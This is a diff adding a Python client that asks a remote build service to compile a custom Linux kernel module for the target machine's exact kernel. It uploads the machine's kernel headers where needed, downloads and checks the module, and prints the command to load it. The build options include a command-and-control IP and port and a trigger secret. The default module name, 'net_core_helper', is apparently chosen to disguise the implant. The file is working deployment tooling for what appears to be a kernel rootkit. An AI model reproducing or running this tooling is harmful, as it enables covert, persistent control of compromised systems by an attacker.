@@ -1,0 +1,174 @@
+#!/usr/bin/env python3
+"""cs_client.py — one-shot client for the compile service.
+
+No GCC, no kernel headers, no source tree needed on the target. Collect the
+kernel identity locally, ask the service to build, poll, download the .ko and
+verify its SHA-256.
+
+Usage:
+  cs_client.py --server http://host:8099 [--token T] [--out module.ko] \
+               [--c2-ip 1.2.3.4] [--c2-port 443] [--module-name foo]
+
+If the service lacks headers for this kernel, pass --upload-headers to stream
+them first (needs /lib/modules/$(uname -r)/build + /usr/src, root only).
+Exit codes: 0 ok, 2 service error, 3 verification failure, 4 headers needed.
+"""
+import argparse
+import hashlib
+import io
+import json
+import os
+import platform
+import subprocess
+import sys
+import tarfile
+import time
+import urllib.error
+import urllib.request
+
+UA = "singularity-cs-client/1"
+
+
+def kernel_info():
+    rel = platform.release()
+    build_dir = f"/lib/modules/{rel}/build"
+    return {
+        "kernel": rel,
+        "machine": platform.machine(),
+        "page_size": os.sysconf("SC_PAGE_SIZE"),
+        "smp": os.cpu_count() or 1,
+        "has_headers": os.path.isdir(build_dir),
+        "distro": _first_line("/etc/os-release"),
+    }
+
+
+def _first_line(path):
+    try:
+        for line in open(path, encoding="utf-8", errors="replace"):
+            if line.startswith("PRETTY_NAME="):
+                return line.split("=", 1)[1].strip().strip('"')
+    except OSError:
+        pass
+    return ""
+
+
+def collect_headers(kver):
+    """tar the build tree (+ real source dir if it is a symlink target)."""
+    rel = kver
+    build = f"/lib/modules/{rel}/build"
+    if not os.path.isdir(build):
+        raise SystemExit("no kernel headers locally — run as root on the target")
+
+    real = os.path.realpath(build)
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w:gz") as tf:
+        # service layout: <kver>/build
+        tf.add(real, arcname=f"{rel}/build")
+        src_root = f"/usr/src/linux-headers-{rel}"
+        if os.path.isdir(src_root) and not real.startswith(src_root):
+            tf.add(src_root, arcname=f"{rel}/src")
+    return buf.getvalue()
+
+
+def api(server, path, method="GET", data=None, token=None, raw=False):
+    req = urllib.request.Request(server.rstrip("/") + path, method=method)
+    req.add_header("User-Agent", UA)
+    if token:
+        req.add_header("X-Token", token)
+    if data is not None:
+        body = data if isinstance(data, bytes) else json.dumps(data).encode()
+        req.data = body
+        req.add_header("Content-Type", "application/octet-stream"
+                       if isinstance(data, bytes) else "application/json")
+    try:
+        with urllib.request.urlopen(req, timeout=120) as r:
+            payload = r.read()
+            return r.status, payload if raw else json.loads(payload or b"{}"), dict(r.headers)
+    except urllib.error.HTTPError as e:
+        body = e.read()
+        try:
+            parsed = json.loads(body or b"{}")
+        except json.JSONDecodeError:
+            parsed = {"err": body.decode(errors="replace")[:200]}
+        return e.code, parsed, dict(e.headers)
+
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--server", required=True)
+    ap.add_argument("--token", default=os.environ.get("CS_TOKEN", ""))
+    ap.add_argument("--out", default="module.ko")
+    ap.add_argument("--c2-ip", default="")
+    ap.add_argument("--c2-port", default="")
+    ap.add_argument("--module-name", default="net_core_helper")
+    ap.add_argument("--trigger-secret", default="")
+    ap.add_argument("--upload-headers", action="store_true")
+    ap.add_argument("--timeout", type=int, default=900)
+    a = ap.parse_args()
+
+    info = kernel_info()
+    print(f"[*] kernel {info['kernel']} ({info['machine']}, {info['distro'] or 'unknown'})")
+
+    cfg = {"MODULE_NAME": a.module_name}
+    if a.c2_ip:
+        cfg["C2_IP"] = a.c2_ip
+    if a.c2_port:
+        cfg["C2_PORT"] = a.c2_port
+    if a.trigger_secret:
+        cfg["TRIGGER_SECRET"] = a.trigger_secret
+
+    st, body, _ = api(a.server, "/build", "POST",
+                      {"kernel": info["kernel"], "config": cfg}, a.token)
+    if st == 409 or (a.upload_headers and st != 202):
+        print("[!] service has no headers for this kernel — uploading")
+        tar = collect_headers(info["kernel"])
+        st, body, _ = api(a.server, f"/headers/{info['kernel']}", "POST", tar, a.token)
+        if st != 200:
+            print(f"[x] header upload failed: {body}")
+            return 4
+        print(f"[+] headers accepted (vermagic {body.get('vermagic')})")
+        st, body, _ = api(a.server, "/build", "POST",
+                          {"kernel": info["kernel"], "config": cfg}, a.token)
+    if st != 202:
+        print(f"[x] build request rejected: {body}")
+        return 2
+
+    jid = body["job"]
+    print(f"[*] job {jid} queued")
+    deadline = time.time() + a.timeout
+    while time.time() < deadline:
+        time.sleep(2)
+        st, body, _ = api(a.server, f"/job/{jid}", token=a.token)
+        if st != 200:
+            print(f"[x] poll failed: {body}")
+            return 2
+        if body["state"] == "done":
+            break
+        if body["state"] == "failed":
+            print(f"[x] build failed: {body.get('error')}")
+            print(body.get("log_tail", "")[-1500:])
+            return 2
+    else:
+        print("[x] timeout")
+        return 2
+
+    st, blob, hdrs = api(a.server, body["url"], token=a.token, raw=True)
+    if st != 200:
+        print("[x] download failed")
+        return 2
+
+    sha = hashlib.sha256(blob).hexdigest()
+    if sha != body["sha256"]:
+        print(f"[x] checksum mismatch: {sha} != {body['sha256']}")
+        return 3
+
+    with open(a.out, "wb") as f:
+        f.write(blob)
+    os.chmod(a.out, 0o644)
+    print(f"[+] {a.out} ({len(blob)} bytes, sha256 {sha[:16]}…)")
+    print(f"[i] load with: sudo insmod {a.out}")
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
